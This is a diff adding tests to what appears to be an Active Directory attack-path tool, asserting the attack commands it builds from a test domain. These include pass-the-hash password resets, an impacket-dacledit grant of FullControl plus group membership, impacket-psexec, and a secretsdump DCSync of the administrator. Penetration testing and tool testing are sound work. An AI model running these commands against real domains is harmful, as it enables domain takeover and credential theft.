@@ -187,6 +187,33 @@ test('collection gaps per host: failed, empty, unreachable, absent', () => {
   assert.match(Q.run('owned-to-da', g, {owned: new Set()}).summary, /no local-admin data for member servers \(a\$: StatusAccessDenied, b\$: collected but empty, c\$: PortNotOpen, d\$: not collected\)/);
 });
 
+test('step commands: filled with real names, the actor\'s Loot secret, and reset passwords carried forward', () => {
+  const celia = I('celia.almeda');
+  const acl = G.shortest([celia], G.daGroups(), {kinds: Gr.ACL_KINDS, free: ['MemberOf']});
+  const c = Q.stepCommands(G, acl, {dcIp: '10.0.0.1', secretFor: i => (i === celia ? {kind: 'nt', value: '31d6cfe0d16ae931b73c59d7e0c089c0'} : null)}).filter(Boolean);
+  assert.deepEqual(c, [
+    "net rpc password 'joe.helpdesk' 'NewPassword123!' --pw-nt-hash -U 'corp.local/celia.almeda%31d6cfe0d16ae931b73c59d7e0c089c0' -S 10.0.0.1",
+    "impacket-dacledit -action write -rights FullControl -principal 'joe.helpdesk' -target 'TIER0 ADMINS' 'corp.local'/'joe.helpdesk':'NewPassword123!' -dc-ip 10.0.0.1 && net rpc group addmem 'TIER0 ADMINS' 'joe.helpdesk' -U 'corp.local/joe.helpdesk%NewPassword123!' -S 10.0.0.1"]);
+  const da = G.shortest([celia], G.daGroups());
+  const d = Q.stepCommands(G, da, {dcIp: '10.0.0.1', ipFor: i => (i === I('ms01$') ? '10.0.0.5' : null), secretFor: i => (i === celia ? {kind: 'password', value: "it's"} : null)});
+  assert.deepEqual(d, [null, "impacket-psexec 'corp.local'/'celia.almeda':'it'\\''s'@10.0.0.5", null, null], 'quotes escaped, IP from the box');
+  // nothing known: visible placeholders, never an unquoted <...> (a shell redirect)
+  const z = Q.stepCommands(G, G.shortest([I('legacy_user')], [I('CORP.LOCAL')]), {}).filter(Boolean);
+  assert.deepEqual(z, ["impacket-secretsdump 'corp.local'/'legacy_user':'<PASS>'@$DC_IP -just-dc-user administrator"]);
+});
+
+test('step commands: every one generated on the fixture parses in bash and zsh', () => {
+  const {execFileSync} = require('child_process');
+  const cmds = new Set();
+  const env = {dcIp: '10.0.0.1', secretFor: i => (i % 2 ? {kind: 'nt', value: 'aad3b435b51404eeaad3b435b51404ee'} : {kind: 'password', value: "P@ss'w0rd!"})};
+  for (const q of Q.QUERIES) {
+    for (const r of Q.run(q.id, G, {owned: G.owned({creds: [{user: 'celia.almeda', scope: 'domain'}, {user: 'web_svc', scope: 'domain'}, {user: 'legacy_user', scope: 'domain'}]}).set, target: I('ms02$')}).rows)
+      for (const c of Q.stepCommands(G, r.path, env)) if (c) cmds.add(c);
+  }
+  assert.ok(cmds.size >= 6, String(cmds.size));
+  for (const c of cmds) for (const sh of ['bash', 'zsh']) execFileSync(sh, ['-n', '-c', c]);   // throws on a syntax error
+});
+
 test('every NEXT step names a card or a hint', () => {
   for (const [k, v] of Object.entries(Q.NEXT)) assert.ok(v.card || v.hint, k);
 });
